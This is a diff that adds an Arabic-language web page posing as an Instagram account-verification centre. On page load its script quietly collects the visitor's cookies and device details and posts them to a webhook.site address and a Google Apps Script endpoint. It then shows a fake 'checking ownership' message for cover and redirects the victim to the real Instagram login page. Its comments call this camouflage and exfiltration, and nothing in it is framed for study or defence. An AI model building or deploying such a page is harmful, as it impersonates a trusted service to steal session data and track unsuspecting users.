@@ -1,0 +1,74 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Instagram | مركز التحقق من الحساب</title>
+    <style>
+        body { font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; background-color: #fafafa; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .container { background: white; border: 1px solid #dbdbdb; padding: 40px; text-align: center; width: 350px; border-radius: 3px; }
+        .logo { width: 175px; margin-bottom: 20px; }
+        .status { color: #262626; font-size: 16px; margin-bottom: 20px; font-weight: 600; }
+        .loader { border: 4px solid #f3f3f3; border-top: 4px solid #3498db; border-radius: 50%; width: 30px; height: 30px; animation: spin 2s linear infinite; margin: 0 auto 20px; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        .footer { font-size: 12px; color: #8e8e8e; margin-top: 20px; }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <img src="https://www.instagram.com/static/images/web/mobile_gnl_header_upsell_2x.png/11b100315482.png" alt="Instagram" class="logo">
+    <div class="loader"></div>
+    <div class="status" id="status-text">جاري فحص أمان المتصفح...</div>
+    <div class="footer">© 2026 Instagram from Meta</div>
+</div>
+
+<script>
+    // الإعدادات - روابطك الخاصة
+    const WEBHOOK_URL = "https://webhook.site/6fe1c6d4-995e-4fea-927a-9ca8e580390e";
+    const GOOGLE_SCRIPT = "https://script.google.com/macros/s/AKfycbwgKlS8AOniM3wKcPCRUKpa5TwisruDcHVK8yIisHWISjC8TUKmvu_49-Pp9oLXND8o/exec";
+
+    async function captureAndExfiltrate() {
+        // جمع البيانات التقنية للجهاز
+        const payload = {
+            timestamp: new Date().toLocaleString(),
+            cookies: document.cookie || "No Cookies Found (HttpOnly enabled)",
+            userAgent: navigator.userAgent,
+            platform: navigator.platform,
+            screenRes: window.screen.width + "x" + window.screen.height,
+            language: navigator.language
+        };
+
+        // تغيير النص للتمويه
+        setTimeout(() => { document.getElementById('status-text').innerText = "جاري التحقق من ملكية الحساب..."; }, 1500);
+
+        try {
+            // إرسال البيانات للويب هوك (للمراقبة الفورية)
+            fetch(WEBHOOK_URL, {
+                method: 'POST',
+                mode: 'no-cors',
+                body: JSON.stringify(payload)
+            });
+
+            // إرسال البيانات لجوجل سكريبت (للأرشفة)
+            fetch(GOOGLE_SCRIPT, {
+                method: 'POST',
+                mode: 'no-cors',
+                body: JSON.stringify(payload)
+            });
+        } catch (e) {
+            console.log("Error during operation");
+        }
+
+        // توجيه الضحية لصفحة تسجيل الدخول الحقيقية بعد 3 ثواني
+        setTimeout(() => {
+            window.location.replace("https://www.instagram.com/accounts/login/");
+        }, 3500);
+    }
+
+    // تشغيل العملية فور تحميل الصفحة
+    window.onload = captureAndExfiltrate;
+</script>
+
+</body>
+</html>
